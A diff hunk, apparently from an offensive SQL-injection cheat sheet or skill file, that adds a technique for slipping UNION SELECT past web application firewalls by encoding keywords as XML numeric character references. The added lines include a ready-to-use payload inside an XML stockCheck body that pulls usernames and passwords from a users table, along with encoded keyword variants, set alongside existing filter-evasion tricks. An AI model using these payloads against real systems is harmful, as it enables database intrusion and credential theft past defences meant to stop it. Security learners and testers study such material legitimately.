@@ -277,6 +277,13 @@ SUBSTRING(x FROM 1 FOR 1)                            # instead of SUBSTRING(x,1,
 UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b     # instead of UNION SELECT 1,2
 LIMIT 1 OFFSET 0                                     # instead of LIMIT 0,1
 # whitespace/encoding stacking: combine case + /**/ + %0a + hex until the signature no longer matches
+# XML / numeric character-reference encoding (when the carrier is an XML / SOAP body):
+#   the WAF inspects raw bytes and sees harmless entities, but the XML parser DECODES them to the keyword
+#   BEFORE the value reaches the SQL query -> the signature never matches. Encode just enough of the keyword.
+<stockCheck><productId>1 &#x55;NION &#x53;ELECT username||0x7e||password FROM users-- -</productId></stockCheck>
+&#85;NION   &#x55;NION                              # decimal / hex char-refs for one leading byte
+&#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;                 # whole keyword as char-refs (SELECT)
+# applies to ANY XML-parsed sink (SOAP, XML-RPC, SAML attribute, XML import); pairs with the waf-bypass skill.
 ```
 
 ---
